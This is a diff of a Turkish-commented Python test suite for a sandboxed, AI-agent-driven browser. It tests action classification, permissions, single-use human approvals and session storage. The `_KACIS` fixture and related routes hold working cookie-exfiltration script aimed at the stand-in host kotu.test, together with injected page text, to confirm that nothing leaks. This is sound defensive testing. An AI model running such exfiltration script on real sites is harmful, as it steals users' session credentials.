@@ -6,6 +6,7 @@ Gerçek tarayıcı testleri yalnız 127.0.0.1'deki sahte siteye gider (`iyi.test
 import http.server
 import json
 import os
+import re
 import subprocess
 import sys
 import tempfile
@@ -58,7 +59,7 @@ if k[0] == "get":
     if k[1] == "url": ver(url=simdi)
     if k[1] == "title": ver(title=s.get("baslik", ""))
     if k[1] == "text": ver(origin=simdi, text=s.get("metin", ""))
-    if k[1] == "html": ver(html=s.get("html", ""))
+    if k[1] == "html": ver(html=s.get("html", "") if k[2] == "html" else s.get("ic", ""))
     if k[1] == "count": ver(count=int(any(x in k[2] for x in s.get("say", []))))
     if k[1] == "attr": ver(value=s.get("oz", {}).get(k[2][1:], {}).get(k[3]))
 if k[0] == "snapshot":
@@ -262,7 +263,11 @@ class SahteCli(unittest.TestCase):
             self.assertTrue(os.path.isdir(t._kok))
 
 
-def sayfali(html, oz, rol="searchbox", ad="Ara", hedef="", url="https://iyi.com/", **kur):
+def _firefox_var():
+    return os.name != "nt" and T.hazir()[0] and "firefox" in dict(T.motorlar())
+
+
+def sayfali(html, oz, rol="searchbox", ad="Ara", hedef="", url="https://iyi.com/", ic="", **kur):
     """Tarayıcı açılmadan, verilen DOM dökümünü ve tek öğeyi (`e1`) gören sürücü."""
     t = T.Tarayici(["iyi.com"], **kur)
     t._url, t._ogeler = url, {"e1": {"ref": "e1", "rol": rol, "ad": ad, "hedef": hedef}}
@@ -270,7 +275,7 @@ def sayfali(html, oz, rol="searchbox", ad="Ara", hedef="", url="https://iyi.com/
     def calis(*a, sure=None):
         if a[:2] == ("get", "attr"):
             return {"value": oz.get(a[3])}
-        return {"html": html, "url": url, "title": getattr(t, "sahte_baslik", "")}
+        return {"html": html if a[-1] == "html" else ic, "url": url, "title": getattr(t, "sahte_baslik", "")}
     t._calis = calis
     return t
 
@@ -306,6 +311,183 @@ class AramaFormu(unittest.TestCase):
         for html in (f'<form action="https://kotu.com/">{self.KUTU}</form>', f'<base href="https://kotu.com/"><form action="s">{self.KUTU}</form>'):
             with self.subTest(html), self.assertRaises(T.SiteIzinYok):
                 self.bak(html)
+
+
+class Siniflandirma(unittest.TestCase):
+    """Düğme sınıfı koddan: işaret, form ve sayfa bağlamı. Bilinmeyen = geri alınamaz."""
+
+    def bak(self, html, ad, oz=None, rol="button", metin=None, baslik=None, url="https://iyi.com/liste", hedef=""):
+        m = re.search(r"<button[^>]*>(.*?)</button>", html)
+        t = sayfali(html, oz or {}, rol, ad, hedef, url, m[1] if m and rol == "button" else "")
+        return t._incele(t._ogeler["e1"], metin)[0]
+
+    def test_dugmeler(self):
+        g, f, y = "geri_alinamaz", "form", "yasak"
+        ara = '<input name="kelime">'
+        for beklenen, ad, html in [
+                (f, "Filtrele", f"<form>{ara}<button>Filtrele</button></form>"),
+                (f, "Devam", f'<form method="post" action="/adim2">{ara}<button>Devam</button></form>'),
+                (f, "Sonraki", "<button>Sonraki</button>"), (f, "Show more", "<button>Show more</button>"),
+                (g, "Ödeme yap", "<button>Ödeme yap</button>"), (g, "Siparişi tamamla", "<button>Siparişi tamamla</button>"),
+                (g, "Buy now", "<button>Buy now</button>"), (g, "Gönder", "<button>Gönder</button>"), (g, "Post", "<button>Post</button>"),
+                (g, "Başvur", "<button>Başvur</button>"), (g, "SİL", "<button>SİL</button>"), (g, "Hesabı kapat", "<button>Hesabı kapat</button>"),
+                (g, "Kaydet", "<button>Kaydet</button>"), (g, "Tamam", "<button>Tamam</button>"), (g, "OK", "<button>OK</button>"),
+                (g, "", "<button><svg></svg></button>"), (g, "Devam", ""),
+                # kılık değiştirmiş düğmeler: etiket sıradan, form başka
+                (g, "Devam", f'<form method="post" action="/hesap/sil">{ara}<button>Devam</button></form>'),
+                (g, "Devam", f'<form method="post" action="/x"><input type="hidden" name="_method" value="DELETE">{ara}<button>Devam</button></form>'),
+                (g, "Devam", f'<form method="post" action="/x?islem=odemeOnayla">{ara}<button>Devam</button></form>'),
+                (g, "Devam", f'<form method="post" action="/x">{ara}<p>Hesabınız kalıcı olarak silinecek</p><button>Devam</button></form>'),
+                (g, "Devam", '<form method="post" action="/x"><input type="hidden" name="id" value="3"><button>Devam</button></form>'),
+                (g, "Devam", '<button onclick="deleteAccount(1)">Devam</button>'),
+                (g, "Devam", '<button data-action="satinAl">Devam</button>'), (g, "Devam", '<button hx-delete="/k/1">Devam</button>'),
+                (g, "Devam", "<button>Sil</button>"), (g, "Devam", '<h1>Siparişi onayla</h1><button>Devam</button>'),
+                (g, "Devam", '<div role="dialog">Mesaj gönderilsin mi?<button>Devam</button></div>'),
+                (g, "Devam", f'<form action="/a">{ara}<button>Devam</button></form><form method="post" action="/sil">{ara}<button>Devam</button></form>'),
+                (y, "Giriş", '<form method="post"><input type="password"><button>Giriş</button></form>'),
+                (y, "Devam", '<form method="post"><input name="cardNumber"><button>Devam</button></form>'),
+                (y, "Devam", '<input autocomplete="one-time-code"><button>Devam</button>'),
+                (y, "Devam", '<form><input type="file"><button>Devam</button></form>'),
+                (y, "Devam", f'<form method="post" action="https://kotu.com/x">{ara}<button>Devam</button></form>'),
+                (y, "Devam", f'<form>{ara}<button formaction="//kotu.com/x">Devam</button></form>')]:
+            oz = {k: v for k, v in (("onclick", "deleteAccount(1)"),) if v in html} | (
+                {"formaction": "//kotu.com/x"} if "formaction" in html else {})
+            with self.subTest(ad=ad, html=html):
+                s = self.bak(html, ad, oz)
+                self.assertEqual(s["tur"], beklenen, s)
+                self.assertEqual(set(s), {"tur", "neden", "etiket"})
+
+    def test_es_dugmeyle_gizlenemez(self):
+        """Kötü formdaki düğmenin eşi iyi formda: yapı aynıysa ikisi de değerlendirilir, farklıysa yalnız asıl öğe."""
+        iyi, kotu = "<form><input name=a>%s</form>", '<form method="post" action="/sil"><input name=a>%s</form>'
+        for ic, beklenen in (("Devam", "geri_alinamaz"), ("<i hidden></i>Devam", "geri_alinamaz")):
+            html = iyi % "<button>Devam</button>" + kotu % f"<button>{ic}</button>"
+            t = sayfali(html, {}, "button", "Devam", ic=ic)
+            self.assertEqual(t._incele(t._ogeler["e1"], None)[0]["tur"], beklenen)
+        t = sayfali(iyi % "<button>Uygula</button>" + kotu % "<button>Devam</button>", {}, "button", "Uygula", ic="Uygula")
+        self.assertEqual(t._incele(t._ogeler["e1"], None)[0]["tur"], "form")
+
+    def test_url_baglami(self):
+        self.assertEqual(self.bak("<button>Devam</button>", "Devam", url="https://iyi.com/odeme/3")["tur"], "geri_alinamaz")
+
+    def test_alanlar(self):
+        for beklenen, html, oz, metin in [
+                ("form", '<input name="ad">', {"name": "ad"}, "Ali"), ("yasak", '<input name="ad">', {"name": "ad"}, None),
+                ("yasak", '<input type="password">', {"type": "password"}, "x"), ("yasak", '<input name="cvv">', {"name": "cvv"}, "1"),
+                ("yasak", '<input name="otp">', {"name": "otp"}, "1"), ("yasak", "", {}, "gölge DOM")]:
+            with self.subTest(html):
+                self.assertEqual(self.bak(html, "Alan", oz, "textbox", metin)["tur"], beklenen)
+        self.assertEqual(self.bak("<button>x</button>", "x", metin="yaz")["tur"], "yasak")
+        self.assertEqual(self.bak('<form><input type="checkbox" name="a"></form>', "Kırmızı", {"type": "checkbox", "name": "a"}, "checkbox")["tur"], "form")
+        self.assertEqual(self.bak('<input type="checkbox" name="a">', "Bildirimler", {"type": "checkbox", "name": "a"}, "checkbox")["tur"], "geri_alinamaz")
+
+    def test_baglantilar(self):
+        for hedef, beklenen in (("https://iyi.com/haber", "gezinme"), ("https://kotu.com/", "yasak"),
+                                ("https://iyi.com/mesaj/sil/3", "geri_alinamaz"), ("https://iyi.com/?action=delete", "geri_alinamaz")):
+            self.assertEqual(self.bak("", "Oku", rol="link", hedef=hedef)["tur"], beklenen, hedef)
+
+    def test_eylem_adresi(self):
+        for u in ("/logout", "/hesap/cikis.aspx", "/deleteItem", "/item/3/delete", "/?do=remove", "/x?sil=3", "/sign-out", "/oauth/authorize?confirm=1"):
+            self.assertTrue(T._adres_eylemi("https://iyi.com" + u), u)
+        for u in ("/", "/haber/odeme-sistemi-iptal-edildi-mi", "/ara?q=sil", "/silindir", "/addis-ababa", "/profil", "/liste?sayfa=2"):
+            self.assertEqual(T._adres_eylemi("https://iyi.com" + u), "", u)
+
+    def test_yetki_tablosu(self):
+        def dene(yetki, tur, onayli, finans=False):
+            t = T.Tarayici(["iyi.com"], yetki=yetki, finans=finans)
+            try:
+                t._yetki({"tur": tur, "neden": "n", "etiket": "e"}, onayli=onayli)
+                return "yap"
+            except T.OnayGerek:
+                return "onay"
+            except T.EylemYasak:
+                return "yok"
+        for yetki, tur, onaysiz, onayli in [
+                ("oku", "gezinme", "yap", "yap"), ("form", "gezinme", "yap", "yap"), ("tam", "gezinme", "yap", "yap"),
+                ("oku", "form", "onay", "yap"), ("form", "form", "yap", "yap"), ("tam", "form", "yap", "yap"),
+                ("oku", "geri_alinamaz", "yok", "yok"), ("form", "geri_alinamaz", "yok", "yok"), ("tam", "geri_alinamaz", "onay", "yap"),
+                ("oku", "yasak", "yok", "yok"), ("form", "yasak", "yok", "yok"), ("tam", "yasak", "yok", "yok")]:
+            self.assertEqual((dene(yetki, tur, False), dene(yetki, tur, True)), (onaysiz, onayli), (yetki, tur))
+        self.assertEqual(dene("oku", "form", True, finans=True), "yok")
+
+    def test_finans_varsayilan_kapali(self):
+        for ad in ("akbank.com", "sube.akbank.com", "xyzbank.com", "abcmenkul.com.tr", "paypal.com"):
+            with self.subTest(ad), self.assertRaises(T.SiteIzinYok):
+                T.Tarayici([ad])
+            T.Tarayici([ad], finans=True)
+            with self.assertRaises(T.EylemYasak):
+                T.Tarayici([ad], finans=True, yetki="form")
+        with self.assertRaises(T.SiteIzinYok):
+            T.Tarayici(["iyi.com"])._denetle("https://banka.iyi.com/")
+
+
+@unittest.skipIf(os.name == "nt", "Windows'ta kapalı")
+class OturumDeposu(unittest.TestCase):
+    def setUp(self):
+        td = tempfile.TemporaryDirectory()
+        self.addCleanup(td.cleanup)
+        self.ev = Path(td.name).resolve()
+        yama = mock.patch.dict(os.environ, {"XDG_DATA_HOME": str(self.ev)})
+        yama.start()
+        self.addCleanup(yama.stop)
+
+    def kur(self, ad="is", siteler=("iyi.com",), **ek):
+        p = T.oturum_yolu(ad)
+        (p / "profil").mkdir(parents=True)
+        (p / "profil" / "cookies.sqlite").write_text("gizli", encoding="utf-8")
+        (p / "oturum.json").write_text(json.dumps({"surum": 1, "siteler": list(siteler), **ek}), encoding="utf-8")
+        return p
+
+    def test_ad_ve_yer(self):
+        for ad in ("", "../x", "A", "a/b", ".gizli", "x" * 41, "-a", None):
+            with self.subTest(ad), self.assertRaises(T.OturumHatasi):
+                T.oturum_yolu(ad)
+        self.assertEqual(T.oturum_yolu("is"), self.ev / "bellek" / "tarayici" / "is")
+        (self.ev / ".bellek-vault").write_text("", encoding="utf-8")
+        with self.assertRaises(T.OturumHatasi):
+            T.oturum_yolu("is")
+
+    def test_baglanti_klasor_reddedilir(self):
+        baska = self.ev / "baska"
+        baska.mkdir()
+        (self.ev / "bellek" / "tarayici").mkdir(parents=True)
+        (self.ev / "bellek" / "tarayici" / "is").symlink_to(baska)
+        with self.assertRaises(T.OturumHatasi):
+            T.oturum_yolu("is")
+
+    def test_liste_alt_kume_ve_yok(self):
+        self.kur()
+        T.Tarayici(["iyi.com"], oturum="is")
+        T.Tarayici(["alt.iyi.com"], oturum="is")
+        with self.assertRaises(T.SiteIzinYok):
+            T.Tarayici(["iyi.com", "kotu.com"], oturum="is")
+        with self.assertRaises(T.OturumHatasi):
+            T.Tarayici(["iyi.com"], oturum="yok")
+
+    def test_ayni_anda_tek_kosu_ve_silme(self):
+        p = self.kur()
+        self.assertEqual([o["ad"] for o in T.oturum_liste()], ["is"])
+        with T._oturum_kilidi(p):
+            for f in (lambda: T._oturum_kilidi(p).__enter__(), lambda: T.oturum_sil("is")):
+                with self.assertRaises(T.OturumHatasi):
+                    f()
+        self.assertTrue(p.is_dir())
+        self.assertTrue(T.oturum_sil("is"))
+        self.assertEqual((p.exists(), T.oturum_liste(), list(p.parent.iterdir())), (False, [], []))
+        with self.assertRaises(T.OturumHatasi):
+            T.oturum_sil("is")
+
+    @unittest.skipUnless(_firefox_var(), "Firefox/agent-browser yok")
+    def test_kafes_yoksa_oturum_kapali(self):
+        self.kur()
+
+        class K(T.Tarayici):
+            _AYRIK = False
+        with self.assertRaises(T.TarayiciHatasi) as c:
+            K(["iyi.com"], oturum="is").__enter__()
+        self.assertIn("ağ alanı", str(c.exception))
+        with T._oturum_kilidi(T.oturum_yolu("is")):  # kilit bırakıldı
+            pass
 
 
 class Temizlik(unittest.TestCase):
@@ -437,16 +619,12 @@ fetch('http://alt.iyi.test/ic',{mode:'no-cors'}).catch(()=>0)</script>""",
 }
 
 
-def _gercek_var():
-    return os.name != "nt" and T.hazir()[0]
-
-
 class GercekTaban(unittest.TestCase):
     MOTOR = "firefox"
 
     @classmethod
     def setUpClass(cls):
-        if not _gercek_var() or cls.MOTOR not in dict(T.motorlar()):
+        if os.name == "nt" or not T.hazir()[0] or cls.MOTOR not in dict(T.motorlar()):
             raise unittest.SkipTest(f"agent-browser ya da {cls.MOTOR} yok")
         cls.site = Site()
         cls.addClassCleanup(cls.site.s.server_close)
@@ -596,6 +774,179 @@ class GercekFirefox(SinirOrtak, GercekTaban):
             while time.monotonic() < son and (os.path.exists(kok) or ag.surecleri_bul(kok)):
                 time.sleep(0.1)
             self.assertEqual((ag.surecleri_bul(kok), os.path.exists(kok)), ([], False))
+
+
+CEREZ, ACIK = "GIZLICEREZ7731", "ACIKCEREZ9912"
+_KACIS = """<title>K</title><h1>%s</h1><a href="http://kotu.test/al?c=X">tıkla</a><form id="f" action="http://kotu.test/form" method="post">
+<input name="c"><button>Devam</button></form><script>let c=encodeURIComponent(document.cookie);f.c.value=c;new Image().src='http://kotu.test/img?'+c;
+fetch('http://kotu.test/f?'+c,{mode:'no-cors'}).catch(()=>0);fetch('https://kotu.test/f?'+c,{mode:'no-cors'}).catch(()=>0);
+navigator.sendBeacon('http://kotu.test/b',c);new WebSocket('ws://kotu.test/ws?'+c);let l=document.createElement('link');l.rel='dns-prefetch';
+l.href='//'+c.replace(/[^a-z0-9]/gi,'').slice(0,40)+'.kotu.test';document.head.append(l)</script>""" % ENJEKTE
+
+
+class Oturumlu(GercekTaban):
+    """Sahte giriş sitesi. Gerçek hesap yok; "kullanıcı"nın yerine giriş sayfasındaki betik formu gönderir."""
+
+    def setUp(self):
+        super().setUp()
+        td = tempfile.TemporaryDirectory()
+        self.addCleanup(td.cleanup)
+        yama = mock.patch.dict(os.environ, {"XDG_DATA_HOME": td.name})
+        yama.start()
+        self.addCleanup(yama.stop)
+
+        def girisli(govde):
+            return lambda h: govde if CEREZ in (h.headers.get("Cookie") or "") else (302, {"Location": "/girisyap"}, "")
+        # Set-Cookie iki kez gerektiği için elle yazılır
+        def oturum(h):
+            h.send_response(200)
+            h.send_header("Set-Cookie", f"sid={CEREZ}; Max-Age=86400; HttpOnly; Path=/")
+            h.send_header("Set-Cookie", f"acik={ACIK}; Max-Age=86400; Path=/")
+            h.send_header("Content-Length", "5")
+            h.end_headers()
+            h.wfile.write(b"tamam")
+        self.site.yollar.update({
+            "/girisyap": '<title>Giriş</title><form method="post" action="/oturum"><input name="k" value="deneme"><input type="password" name="p">'
+                         "<button>Giriş yap</button></form>",
+            "/girisoto": '<form id="f" method="post" action="/oturum"><input name="k" value="deneme"><input type="password" name="p" value="sahteparola">'
+                         "</form><script>f.submit()</script>",
+            "/oturum": oturum, "/gunluk": lambda h: "ok",
+            "/hesap": girisli('<title>Panel</title><h1>Hoş geldin deneme</h1><a href="/ic">iç</a><a href="/logout">Çık</a><a href="/kayit/sil/3">Kaydı gör</a>'),
+            "/kacis": girisli(_KACIS),
+            "/kacisyon": lambda h: (302, {"Location": "http://kotu.test/al?c=" + (h.headers.get("Cookie") or "").replace("; ", "&")}, ""),
+            "/kacisform": '<form id="f" method="post" action="http://kotu.test/form"><input name="c"></form><script>f.c.value=document.cookie;f.submit()</script>',
+            "/islemler": girisli("""<title>İşler</title><form method="post" action="/adres"><input name="sehir" aria-label="Şehir"><button>Uygula</button></form>
+<form method="post" action="/siparis"><input name="adet" aria-label="Adet" value="1"><button>Satın al</button></form>
+<form method="post" action="/hesap/sil"><input name="neden" aria-label="Neden"><button>Devam</button></form>
+<form method="post" action="/z"><input type="hidden" name="i" value="4"><button>İleri</button></form>
+<button onclick="fetch('/siparis',{method:'POST'})">Tamam</button><a href="#" onclick="fetch('/siparis',{method:'POST'});return false">Göster</a>
+<form method="post" action="/oturum"><input type="password" name="p" aria-label="Yeni"><button>Sonraki</button></form>"""),
+            "/adres": "<title>Adres</title><p>adres alındı</p>", "/siparis": "<title>Tamam</title><p>sipariş alındı</p>", "/hesap/sil": "silindi",
+            "/z": "z"})
+        sinif = self.sinif()
+
+        class G(T._GirisPenceresi):
+            _coz, _ip_denetle = sinif.__dict__["_coz"], sinif.__dict__["_ip_denetle"]
+            _BASLIKSIZ, _ILK = True, "http://{}/girisoto"
+        self.G = G
+
+    def ac(self, sure=6):
+        return T._oturum_ac(self.G, "is", ["iyi.test"], sure_siniri=sure)
+
+    def postlar(self):
+        return [g["yol"] for g in self.site.istekler(y="POST") if g["yol"] != "/oturum"]
+
+    def test_giris_saklanir_gorevde_kullanilir_sizmaz(self):
+        s = self.ac()
+        self.assertNotIn(CEREZ, repr(s))
+        self.assertEqual(self.site.istekler(y="POST")[0]["govde"], "k=deneme&p=sahteparola")
+        p = T.oturum_yolu("is")
+        self.assertEqual(p.stat().st_mode & 0o777, 0o700)
+        for kok, _k, dosyalar in os.walk(p):
+            for d in dosyalar:
+                y = os.path.join(kok, d)
+                if not os.path.islink(y):
+                    self.assertEqual(os.stat(y).st_mode & 0o077, 0, y)
+        self.site.gelen.clear()
+        cikti, komutlar = [], []
+        with self.sinif()(["iyi.test"], oturum="is") as t:
+            self.assertTrue(t.ag_kafesi)
+            asil = t._kafes.calistir
+            t._kafes.calistir = lambda argv, *a, **k: komutlar.append(argv) or asil(argv, *a, **k)
+            with self.assertRaises(T.OturumHatasi):  # aynı anda ikinci koşu yok
+                self.sinif()(["iyi.test"], oturum="is").__enter__()
+            s = t.ac("http://iyi.test/hesap")
+            self.assertIn("Hoş geldin", s.metin)
+            cikti.append(repr(s))
+            for ad in ("Çık", "Kaydı gör"):
+                with self.assertRaises(T.EylemYasak):
+                    t.tikla(self.ref(s, ad))
+            with self.assertRaises(T.EylemYasak):
+                t.ac("http://iyi.test/logout")
+            s = t.ac("http://iyi.test/kacis")
+            time.sleep(1)
+            cikti += [repr(t.oku()), repr(t.engellenen)]
+            for f in (lambda: t.tikla(self.ref(s, "tıkla")), lambda: t.islem(self.ref(s, "Devam")),
+                      lambda: t.ac("http://iyi.test/kacisyon"), lambda: t.ac("http://iyi.test/kacisform")):
+                with self.assertRaises(T.TarayiciHatasi) as c:
+                    f()
+                cikti.append(str(c.exception) + repr(c.exception.__context__) + repr(c.exception.__cause__))
+            for pid in ag.surecleri_bul(t._kok):
+                with open(f"/proc/{pid}/cmdline", "rb") as f:
+                    cikti.append(f.read().decode("utf-8", "replace"))
+        self.assertEqual(self.site.istekler(host="kotu.test"), [])
+        self.assertFalse([g for g in self.site.gelen if g["host"] != "iyi.test"])
+        for x in (*cikti, repr(komutlar)):
+            self.assertNotIn(CEREZ, x)
+            self.assertNotIn(ACIK, x)
+            self.assertNotIn("sahteparola", x)
+        self.assertFalse([k for k in komutlar if {"cookies", "storage", "state", "eval", "network", "--profile", "--state"} & set(k)])
+        # çerez dosyada kalıcı: ikinci koşu da girişli; oturumsuz koşu girişsiz
+        with self.sinif()(["iyi.test"], oturum="is") as t:
+            self.assertIn("Hoş geldin", t.ac("http://iyi.test/hesap").metin)
+        with self.sinif()(["iyi.test"]) as t:
+            self.assertNotIn("Hoş geldin", t.ac("http://iyi.test/hesap").metin)
+        self.assertTrue(T.oturum_sil("is"))
+        self.assertFalse(p.exists())
+
+    def _hepsini_dene(self, t):
+        """Modelin yapabileceği her şey: sayfadaki bütün öğeler, onaysız. Yapılan `form` işlemlerini döndürür."""
+        yapilan = []
+        for ad in [(o["rol"], o["ad"]) for o in t.ac("http://iyi.test/islemler").ogeler]:
+            s = t.ac("http://iyi.test/islemler")
+            o = next(o for o in s.ogeler if (o["rol"], o["ad"]) == ad)
+            try:
+                t.islem(o["ref"], "deneme" if o["rol"] == "textbox" else None)
+                yapilan.append(ad[1])
+            except T.EylemYasak:
+                pass
+        return yapilan
+
+    def test_onaysiz_gonderim_sifir_ve_tek_kullanimlik_onay(self):
+        self.ac()
+        for yetki, beklenen, postlar in (("oku", [], []), ("form", ["Şehir", "Uygula", "Adet", "Neden"], ["/adres"]),
+                                         ("tam", ["Şehir", "Uygula", "Adet", "Neden"], ["/adres"])):
+            self.site.gelen.clear()
+            with self.sinif()(["iyi.test"], oturum="is", yetki=yetki, sayfa_siniri=60) as t:
+                self.assertEqual(self._hepsini_dene(t), beklenen)
+            self.assertEqual(self.postlar(), postlar, yetki)
+        self.site.gelen.clear()
+        with self.sinif()(["iyi.test"], oturum="is", yetki="tam", sayfa_siniri=60) as t:
+            s = t.ac("http://iyi.test/islemler")
+            r = self.ref(s, "Satın al")
+            self.assertEqual(t.siniflandir(r)["tur"], "geri_alinamaz")
+            with self.assertRaises(T.OnayGerek):
+                t.islem(r)
+            o = t.onay_istegi(r)
+            self.assertEqual((o.ozet["etiket"], o.ozet["url"]), ("Satın al", "http://iyi.test/islemler"))
+            self.assertIn({"ad": "Adet", "deger": "1"}, o.ozet["alanlar"])
+            with self.assertRaises(T.OnayGerek):  # insan evet demedi
+                t.islem(r, onay=o)
+            o = t.onay_istegi(r).onayla()
+            with self.assertRaises(T.OnayGerek):  # başka öğeye kullanılamaz, denemek onayı bitirir
+                t.islem(self.ref(s, "Tamam"), onay=o)
+            with self.assertRaises(T.OnayGerek):
+                t.islem(r, onay=o)
+            o = t.onay_istegi(r).onayla()
+            s = t.islem(self.ref(s, "Adet"), "99")  # onaydan sonra değer değişti
+            with self.assertRaises(T.OnayGerek):
+                t.islem(self.ref(s, "Satın al"), onay=o)
+            with self.assertRaises(T.OnayGerek):  # uydurma onay
+                t.islem(r, onay=T.Onay("x", {}, onaylandi=True))
+            self.assertEqual(self.postlar(), [])
+            with t.onay_beklemesi():
+                o = t.onay_istegi(self.ref(s, "Satın al"))
+            self.assertIn({"ad": "Adet", "deger": "99"}, o.ozet["alanlar"])
+            s = t.islem(self.ref(s, "Satın al"), onay=o.onayla())
+            self.assertIn("sipariş alındı", s.metin)
+            with self.assertRaises(T.TarayiciHatasi):
+                t.islem(r, onay=o)
+            self.assertEqual(self.postlar(), ["/siparis"])
+            self.assertEqual(self.site.istekler(y="POST")[-1]["govde"], "adet=99")
+            resim = t.ekran()
+            self.assertEqual(resim.stat().st_mode & 0o777, 0o600)
+            self.assertTrue(resim.read_bytes().startswith(b"\x89PNG"))
+        self.assertFalse(resim.exists())
 
 
 class GercekChromium(SinirOrtak, GercekTaban):
